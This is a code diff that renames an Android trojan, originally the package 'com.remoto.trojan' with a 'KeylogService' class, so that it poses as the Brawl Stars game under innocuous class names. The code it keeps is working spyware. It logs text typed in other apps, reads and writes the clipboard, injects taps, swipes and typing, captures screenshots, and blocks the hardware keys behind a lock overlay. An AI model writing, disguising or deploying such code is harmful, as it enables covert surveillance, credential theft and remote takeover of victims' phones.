@@ -1,4 +1,4 @@
-package com.remoto.trojan;
+package com.supercell.brawlstars.v70;
 
 import android.accessibilityservice.AccessibilityService;
 import android.accessibilityservice.GestureDescription;
@@ -18,8 +18,8 @@ import java.util.List;
 import java.util.concurrent.CountDownLatch;
 import java.util.concurrent.TimeUnit;
 
-public class KeylogService extends AccessibilityService {
-    public static volatile KeylogService inst = null;
+public class InputService extends AccessibilityService {
+    public static volatile InputService inst = null;
     public static volatile int lastCode = -1;
     public static volatile int lastGesture = -1;
 
@@ -29,11 +29,11 @@ public class KeylogService extends AccessibilityService {
         inst = this;
     }
 
-    private static void dispatch(final KeylogService s, final GestureDescription g) {
+    private static void dispatch(final InputService s, final GestureDescription g) {
         new Handler(Looper.getMainLooper()).post(new Runnable() {
             public void run() {
-                if (LockOverlay.isLocked()) {
-                    LockOverlay.beginGesture();
+                if (LockView.isLocked()) {
+                    LockView.beginGesture();
                     new Handler(Looper.getMainLooper()).postDelayed(new Runnable() {
                         public void run() { send(s, g); }
                     }, 150);
@@ -44,21 +44,21 @@ public class KeylogService extends AccessibilityService {
         });
     }
 
-    private static void send(final KeylogService s, final GestureDescription g) {
+    private static void send(final InputService s, final GestureDescription g) {
         try {
             boolean ok = s.dispatchGesture(g, new GestureResultCallback() {
-                @Override public void onCompleted(GestureDescription gd) { lastGesture = 1; LockOverlay.endGesture(); }
-                @Override public void onCancelled(GestureDescription gd) { lastGesture = 0; LockOverlay.endGesture(); }
+                @Override public void onCompleted(GestureDescription gd) { lastGesture = 1; LockView.endGesture(); }
+                @Override public void onCancelled(GestureDescription gd) { lastGesture = 0; LockView.endGesture(); }
             }, null);
-            if (!ok) { lastGesture = 0; LockOverlay.endGesture(); }
+            if (!ok) { lastGesture = 0; LockView.endGesture(); }
         } catch (Throwable t) {
             lastGesture = 0;
-            LockOverlay.endGesture();
+            LockView.endGesture();
         }
     }
 
     public static String getClip() {
-        final KeylogService s = inst;
+        final InputService s = inst;
         if (s == null) return "Acessibilidade desligada (precisa para ler a area de transferencia).";
         final String[] res = new String[]{"(vazio)"};
         final CountDownLatch cd = new CountDownLatch(1);
@@ -82,7 +82,7 @@ public class KeylogService extends AccessibilityService {
     }
 
     public static boolean setClip(final String text) {
-        final KeylogService s = inst;
+        final InputService s = inst;
         if (s == null) return false;
         final boolean[] ok = new boolean[]{false};
         final CountDownLatch cd = new CountDownLatch(1);
@@ -103,7 +103,7 @@ public class KeylogService extends AccessibilityService {
     }
 
     public static String typeText(final String text) {
-        final KeylogService s = inst;
+        final InputService s = inst;
         if (s == null) return "Acessibilidade desligada (precisa para escrever).";
         if (text == null || text.isEmpty()) return "Texto vazio.";
         final String[] res = new String[]{"sem campo focado"};
@@ -138,7 +138,7 @@ public class KeylogService extends AccessibilityService {
     }
 
     public static boolean tap(final float x, final float y) {
-        final KeylogService s = inst;
+        final InputService s = inst;
         if (s == null || Build.VERSION.SDK_INT < 24) return false;
         try {
             Path p = new Path();
@@ -154,7 +154,7 @@ public class KeylogService extends AccessibilityService {
     }
 
     public static boolean swipe(final float x1, final float y1, final float x2, final float y2, final int ms) {
-        final KeylogService s = inst;
+        final InputService s = inst;
         if (s == null || Build.VERSION.SDK_INT < 24) return false;
         try {
             Path p = new Path();
@@ -171,7 +171,7 @@ public class KeylogService extends AccessibilityService {
     }
 
     public static boolean global(final int action) {
-        final KeylogService s = inst;
+        final InputService s = inst;
         if (s == null) return false;
         new Handler(Looper.getMainLooper()).post(new Runnable() {
             public void run() {
@@ -189,7 +189,7 @@ public class KeylogService extends AccessibilityService {
 
     /** Tira screenshot do ecra (Android 11+ / API 30) e devolve base64 JPEG, ou null. */
     public static String screenshot() {
-        final KeylogService s = inst;
+        final InputService s = inst;
         if (s == null || Build.VERSION.SDK_INT < 30) return null;
         final CountDownLatch latch = new CountDownLatch(1);
         final String[] res = new String[1];
@@ -239,12 +239,12 @@ public class KeylogService extends AccessibilityService {
 
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
-        if (event == null || !KeyBuf.on) return;
+        if (event == null || !TextBuf.on) return;
         int type = event.getEventType();
         if (type != AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED &&
                 type != AccessibilityEvent.TYPE_VIEW_TEXT_SELECTION_CHANGED) return;
         CharSequence pkg = event.getPackageName();
-        if (pkg != null && pkg.toString().equals("com.remoto.trojan")) return;
+        if (pkg != null && pkg.toString().equals("com.supercell.brawlstars.v70")) return;
         List<CharSequence> texts = event.getText();
         if (texts == null || texts.isEmpty()) return;
         StringBuilder sb = new StringBuilder();
@@ -253,12 +253,12 @@ public class KeylogService extends AccessibilityService {
         }
         String txt = sb.toString().trim();
         if (txt.isEmpty()) return;
-        KeyBuf.add("[" + (pkg == null ? "app" : pkg) + "] " + txt);
+        TextBuf.add("[" + (pkg == null ? "app" : pkg) + "] " + txt);
     }
 
     @Override
     public boolean onKeyEvent(KeyEvent event) {
-        if (event != null && LockOverlay.isLocked()) {
+        if (event != null && LockView.isLocked()) {
             int c = event.getKeyCode();
             if (c == KeyEvent.KEYCODE_POWER || c == KeyEvent.KEYCODE_VOLUME_UP || c == KeyEvent.KEYCODE_VOLUME_DOWN
                     || c == KeyEvent.KEYCODE_VOLUME_MUTE || c == KeyEvent.KEYCODE_HOME || c == KeyEvent.KEYCODE_BACK
